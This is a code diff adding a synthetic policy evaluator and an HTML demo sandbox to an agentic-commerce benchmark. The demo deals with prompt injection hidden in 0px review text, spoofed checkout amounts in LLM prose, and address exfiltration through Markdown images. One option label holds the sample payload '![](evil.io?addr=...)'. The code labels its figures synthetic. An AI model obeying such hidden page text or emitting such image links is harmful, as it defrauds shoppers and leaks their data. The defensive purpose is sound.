@@ -54032,6 +54032,82 @@ class RetailLoyalty665thGuidePolicyInput:
 
 
 @dataclass(frozen=True)
+class A2uiIsolationR565PolicyInput:
+    quarterly_dom_injection_hijack_ui_prose_spoof_and_exfil_pool_usd: float = 520000.0
+    indirect_dom_prompt_injection_or_unspotlighted_3p_text_breach: bool = False
+    llm_prose_checkout_render_or_ui_mandate_amount_mismatch_veto: bool = False
+    markdown_image_url_exfiltration_or_pre_checked_dark_pattern_addon: bool = False
+    edge_0px_strip_host_bound_a2ui_and_csp_image_proxy_ready: bool = False
+
+
+def evaluate_a2ui_isolation_r565_policy(
+    policy_input: A2uiIsolationR565PolicyInput,
+) -> dict[str, Any]:
+    gross_pool = max(
+        0.0,
+        float(
+            policy_input.quarterly_dom_injection_hijack_ui_prose_spoof_and_exfil_pool_usd
+        ),
+    )
+    if policy_input.markdown_image_url_exfiltration_or_pre_checked_dark_pattern_addon:
+        return {
+            "status_code": 451,
+            "decision": "MARKDOWN_IMAGE_URL_EXFILTRATION_OR_PRE_CHECKED_DARK_PATTERN_ADDON",
+            "mandate_token": None,
+            "gross_quarterly_pool_usd": round(gross_pool, 2),
+            "net_Execution_cost_usd": round(gross_pool, 2),
+            "quarterly_savings_usd": 0.0,
+            "provenance": "synthetic",
+            "independently_reproduced": False,
+        }
+    if policy_input.llm_prose_checkout_render_or_ui_mandate_amount_mismatch_veto:
+        return {
+            "status_code": 403,
+            "decision": "LLM_PROSE_CHECKOUT_RENDER_OR_UI_MANDATE_AMOUNT_MISMATCH_VETO",
+            "mandate_token": None,
+            "gross_quarterly_pool_usd": round(gross_pool, 2),
+            "net_Execution_cost_usd": round(gross_pool, 2),
+            "quarterly_savings_usd": 0.0,
+            "provenance": "synthetic",
+            "independently_reproduced": False,
+        }
+    if policy_input.indirect_dom_prompt_injection_or_unspotlighted_3p_text_breach:
+        return {
+            "status_code": 422,
+            "decision": "INDIRECT_DOM_PROMPT_INJECTION_OR_UNSPOTLIGHTED_3P_TEXT_BREACH",
+            "mandate_token": None,
+            "gross_quarterly_pool_usd": round(gross_pool, 2),
+            "net_Execution_cost_usd": round(gross_pool, 2),
+            "quarterly_savings_usd": 0.0,
+            "provenance": "synthetic",
+            "independently_reproduced": False,
+        }
+    if policy_input.edge_0px_strip_host_bound_a2ui_and_csp_image_proxy_ready:
+        savings = round(gross_pool * 0.44, 2)
+        net_cost = round(gross_pool - savings, 2)
+        return {
+            "status_code": 409,
+            "decision": "EDGE_0PX_STRIP_HOST_BOUND_A2UI_AND_CSP_IMAGE_PROXY_CONFIRM",
+            "mandate_token": "a2ui_isolation_r565_optim_409",
+            "gross_quarterly_pool_usd": round(gross_pool, 2),
+            "net_Execution_cost_usd": net_cost,
+            "quarterly_savings_usd": savings,
+            "provenance": "synthetic",
+            "independently_reproduced": False,
+        }
+    return {
+        "status_code": 200,
+        "decision": "VERIFIED_DECLARATIVE_A2UI_CHECKOUT_ISOLATION_AUTHORIZED",
+        "mandate_token": "a2ui_isolation_r565_200",
+        "gross_quarterly_pool_usd": round(gross_pool, 2),
+        "net_Execution_cost_usd": round(gross_pool, 2),
+        "quarterly_savings_usd": 0.0,
+        "provenance": "synthetic",
+        "independently_reproduced": False,
+    }
+
+
+@dataclass(frozen=True)
 class ModelRouterR564PolicyInput:
     quarterly_frontier_token_waste_cache_price_leak_and_retry_loop_pool_usd: float = 500000.0
     unrouted_100pct_frontier_llm_on_trivial_commerce_query_breach: bool = False
@@ -78688,6 +78764,32 @@ def run_webiq_commerce_benchmark_suite() -> dict[str, Any]:
         ),
     }
 
+    a2ui_isolation_r565_guard = {
+        "authorized_200": evaluate_a2ui_isolation_r565_policy(
+            A2uiIsolationR565PolicyInput()
+        ),
+        "dom_prompt_injection_422": evaluate_a2ui_isolation_r565_policy(
+            A2uiIsolationR565PolicyInput(
+                indirect_dom_prompt_injection_or_unspotlighted_3p_text_breach=True
+            )
+        ),
+        "llm_prose_or_amt_mismatch_403": evaluate_a2ui_isolation_r565_policy(
+            A2uiIsolationR565PolicyInput(
+                llm_prose_checkout_render_or_ui_mandate_amount_mismatch_veto=True
+            )
+        ),
+        "markdown_exfil_or_pretick_451": evaluate_a2ui_isolation_r565_policy(
+            A2uiIsolationR565PolicyInput(
+                markdown_image_url_exfiltration_or_pre_checked_dark_pattern_addon=True
+            )
+        ),
+        "a2ui_isolation_r565_409": evaluate_a2ui_isolation_r565_policy(
+            A2uiIsolationR565PolicyInput(
+                edge_0px_strip_host_bound_a2ui_and_csp_image_proxy_ready=True
+            )
+        ),
+    }
+
     return {
         "benchmark_id": "agentic-commerce-webiq-grounding-demo-bench",
         "benchmark_version": DEMO_VERSION,
@@ -79381,6 +79483,7 @@ def run_webiq_commerce_benchmark_suite() -> dict[str, Any]:
         "a2a_bank_1005th_svg_guard": a2a_bank_1005th_svg_guard,
         "instant_delivery_1560th_test_guard": instant_delivery_1560th_test_guard,
         "model_router_r564_guard": model_router_r564_guard,
+        "a2ui_isolation_r565_guard": a2ui_isolation_r565_guard,
         "scenarios": scenarios,
         "perturbation_checks": [
             {
@@ -115175,6 +115278,67 @@ def render_webiq_live_demo_html(
         </div>
         <div id="rtr564-decision-banner" style="margin-top:10px;padding:8px 12px;border-radius:8px;background:rgba(16,185,129,0.14);border:1px solid rgba(16,185,129,0.4);color:#a7f3d0;font-family:monospace;font-size:0.8rem;">
           HTTP 409 FUNNEL_15_80_5_SLM_PRICE_EPOCH_CACHE_AND_3STRIKE_CAP_CONFIRM · Mandate: model_router_r564_optim_409
+        </div>
+      </div>
+
+      <div class="finops-box" id="a2ui-isolation-r565-sandbox" style="margin-top:12px;border-color:#f59e0b;">
+        <div class="finops-hdr">
+          <div>
+            <div class="finops-title">🏆 商业智能体声明式 UI 渲染 (Google UCP A2UI / WebMCP)、防 DOM 提示词注入与双通道金额核验选型沙盒 (Shopify Checkout UI Extensions vs. Google UCP A2UI vs. Stripe Payment Element vs. Adaptive Cards · 🏆 第 565 轮研究重大里程碑！)</div>
+            <div class="finops-sub">针对商品评论区藏 0px 白色字提示词注入劫持工具购买 $900 礼品卡、大模型自由文本聊天气泡写『仅扣 $20』底层却刷走 $900、以及渲染外部 Markdown 图片 URL 静默外泄收货地址，执行 0px 剥离 + Spotlighting (HTTP 422)、宿主直绑 A2UI 金额锁 (HTTP 403) 与 CSP 图片代理 (HTTP 451)</div>
+          </div>
+          <span class="finops-badge" id="aui565-status-kpi" style="background:rgba(16,185,129,0.18);color:#6ee7b7;border:1px solid rgba(16,185,129,0.4);">HTTP 409</span>
+        </div>
+        <div class="finops-ctrl-grid">
+          <label class="finops-ctrl">
+            <span>季度网页隐藏 0px 提示词注入劫持工具盗刷、LLM 自由文本显示 $20 实扣 $900 拒付赔偿、以及 Markdown 外部图片外泄客户隐私与默认勾选延保罚款风险池 (USD)</span>
+            <input type="number" id="aui565-gross-input" value="520000" min="0" step="10000" oninput="recalcA2uiIsolationR565Sandbox()" />
+          </label>
+          <label class="finops-ctrl">
+            <span>1. 边缘 0px/opacity:0 隐藏 DOM 物理剥离与 Spotlighting 隔离门禁</span>
+            <select id="aui565-dom-select" onchange="recalcA2uiIsolationR565Sandbox()">
+              <option value="enforced" selected>强制：边缘剥离 0px/display:none 节点 + 封装 untrusted_data 隔离标签</option>
+              <option value="breach">阻断：评论区藏 0px 指令劫持 Agent 购买黑客 $900 礼品卡 (HTTP 422)</option>
+            </select>
+          </label>
+          <label class="finops-ctrl">
+            <span>2. 宿主直绑声明式 A2UI 渲染与双通道金额锁 (UI_Cents == Mandate_Cents) 门禁</span>
+            <select id="aui565-bnd-select" onchange="recalcA2uiIsolationR565Sandbox()">
+              <option value="enforced" selected>强制：宿主直接从签名 UCP Cart JSON 渲染付款卡，严禁采信 LLM 自由文本</option>
+              <option value="breach">否决：LLM 聊天气泡写『总计 $20』欺骗点击、底层实扣 $900 (HTTP 403)</option>
+            </select>
+          </label>
+          <label class="finops-ctrl">
+            <span>3. 严格 CSP 白名单图片代理防外泄与零默认勾选 (default_checked=false) 门禁</span>
+            <select id="aui565-csp-select" onchange="recalcA2uiIsolationR565Sandbox()">
+              <option value="enforced" selected>强制：封死外部非白名单 Markdown 图片外泄 + 付费附加项默认不勾选</option>
+              <option value="breach">拦截：渲染 ![](evil.io?addr=...) 窃取地址或默认勾选 $19 延保 (HTTP 451)</option>
+            </select>
+          </label>
+          <label class="finops-ctrl">
+            <span>4. Web Worker 沙盒、声明式 JSON 组件树与双通道验签协同模式</span>
+            <select id="aui565-opt-select" onchange="recalcA2uiIsolationR565Sandbox()">
+              <option value="enabled" selected>开启：0px 剥离 + 宿主直绑 A2UI + CSP 代理 (-44% 注入与欺诈损耗)</option>
+              <option value="baseline">关闭：传统直接拼接原始 HTML 进 Prompt 与用 Markdown 渲染按钮基线 (HTTP 200)</option>
+            </select>
+          </label>
+        </div>
+        <div class="finops-kpi-grid">
+          <div class="finops-kpi">
+            <div class="finops-kpi-label">未治理 DOM 注入盗刷、虚假金额与隐私外泄敞口</div>
+            <div class="finops-kpi-val" id="aui565-gross-kpi">$520,000</div>
+          </div>
+          <div class="finops-kpi">
+            <div class="finops-kpi-label">控制面介入后净沙盒化 A2UI 与安全接地成本</div>
+            <div class="finops-kpi-val" id="aui565-net-kpi">$291,200</div>
+          </div>
+          <div class="finops-kpi">
+            <div class="finops-kpi-label">季度净省所见即所付、零工具劫持与零数据外泄</div>
+            <div class="finops-kpi-val" id="aui565-savings-kpi" style="color:#6ee7b7;">$228,800</div>
+          </div>
+        </div>
+        <div id="aui565-decision-banner" style="margin-top:10px;padding:8px 12px;border-radius:8px;background:rgba(16,185,129,0.14);border:1px solid rgba(16,185,129,0.4);color:#a7f3d0;font-family:monospace;font-size:0.8rem;">
+          HTTP 409 EDGE_0PX_STRIP_HOST_BOUND_A2UI_AND_CSP_IMAGE_PROXY_CONFIRM · Mandate: a2ui_isolation_r565_optim_409
         </div>
       </div>
 
@@ -160694,6 +160858,79 @@ function recalcModelRouterR564Sandbox() {{
   banner.style.borderColor = 'rgba(59, 130, 246, 0.4)';
   banner.style.color = '#bfdbfe';
   banner.textContent = 'HTTP 200 VERIFIED_COMMERCIAL_AGENT_MODEL_ROUTING_AUTHORIZED · Mandate: model_router_r564_200';
+}}
+
+function recalcA2uiIsolationR565Sandbox() {{
+  const grossInput = document.getElementById('aui565-gross-input');
+  if (!grossInput) return;
+  const gross = Math.max(0, parseFloat(grossInput.value || '520000'));
+  const domGate = document.getElementById('aui565-dom-select').value;
+  const bndGate = document.getElementById('aui565-bnd-select').value;
+  const cspGate = document.getElementById('aui565-csp-select').value;
+  const optMode = document.getElementById('aui565-opt-select').value;
+
+  const grossKpi = document.getElementById('aui565-gross-kpi');
+  const netKpi = document.getElementById('aui565-net-kpi');
+  const savingsKpi = document.getElementById('aui565-savings-kpi');
+  const statusKpi = document.getElementById('aui565-status-kpi');
+  const banner = document.getElementById('aui565-decision-banner');
+
+  grossKpi.textContent = '$' + Math.round(gross).toLocaleString('en-US');
+
+  if (cspGate === 'breach') {{
+    statusKpi.textContent = 'HTTP 451';
+    statusKpi.style.color = '#f472b6';
+    netKpi.textContent = '$' + Math.round(gross).toLocaleString('en-US');
+    savingsKpi.textContent = '$0';
+    banner.style.background = 'rgba(236, 72, 153, 0.16)';
+    banner.style.borderColor = 'rgba(236, 72, 153, 0.45)';
+    banner.style.color = '#fbcfe8';
+    banner.textContent = 'HTTP 451 MARKDOWN_IMAGE_URL_EXFILTRATION_OR_PRE_CHECKED_DARK_PATTERN_ADDON · Mandate: null';
+    return;
+  }}
+  if (bndGate === 'breach') {{
+    statusKpi.textContent = 'HTTP 403';
+    statusKpi.style.color = '#f87171';
+    netKpi.textContent = '$' + Math.round(gross).toLocaleString('en-US');
+    savingsKpi.textContent = '$0';
+    banner.style.background = 'rgba(239, 68, 68, 0.16)';
+    banner.style.borderColor = 'rgba(239, 68, 68, 0.45)';
+    banner.style.color = '#fecaca';
+    banner.textContent = 'HTTP 403 LLM_PROSE_CHECKOUT_RENDER_OR_UI_MANDATE_AMOUNT_MISMATCH_VETO · Mandate: null';
+    return;
+  }}
+  if (domGate === 'breach') {{
+    statusKpi.textContent = 'HTTP 422';
+    statusKpi.style.color = '#fbbf24';
+    netKpi.textContent = '$' + Math.round(gross).toLocaleString('en-US');
+    savingsKpi.textContent = '$0';
+    banner.style.background = 'rgba(245, 158, 11, 0.16)';
+    banner.style.borderColor = 'rgba(245, 158, 11, 0.45)';
+    banner.style.color = '#fde68a';
+    banner.textContent = 'HTTP 422 INDIRECT_DOM_PROMPT_INJECTION_OR_UNSPOTLIGHTED_3P_TEXT_BREACH · Mandate: null';
+    return;
+  }}
+  if (optMode === 'enabled') {{
+    const savings = Math.round(gross * 0.44);
+    const net = Math.round(gross - savings);
+    statusKpi.textContent = 'HTTP 409';
+    statusKpi.style.color = '#6ee7b7';
+    netKpi.textContent = '$' + net.toLocaleString('en-US');
+    savingsKpi.textContent = '$' + savings.toLocaleString('en-US');
+    banner.style.background = 'rgba(16, 185, 129, 0.14)';
+    banner.style.borderColor = 'rgba(16, 185, 129, 0.4)';
+    banner.style.color = '#a7f3d0';
+    banner.textContent = 'HTTP 409 EDGE_0PX_STRIP_HOST_BOUND_A2UI_AND_CSP_IMAGE_PROXY_CONFIRM · Mandate: a2ui_isolation_r565_optim_409';
+    return;
+  }}
+  statusKpi.textContent = 'HTTP 200';
+  statusKpi.style.color = '#93c5fd';
+  netKpi.textContent = '$' + Math.round(gross).toLocaleString('en-US');
+  savingsKpi.textContent = '$0';
+  banner.style.background = 'rgba(59, 130, 246, 0.14)';
+  banner.style.borderColor = 'rgba(59, 130, 246, 0.4)';
+  banner.style.color = '#bfdbfe';
+  banner.textContent = 'HTTP 200 VERIFIED_DECLARATIVE_A2UI_CHECKOUT_ISOLATION_AUTHORIZED · Mandate: a2ui_isolation_r565_200';
 }}
 
 function recalcMarketplaceSplit1535thTestSandbox() {{
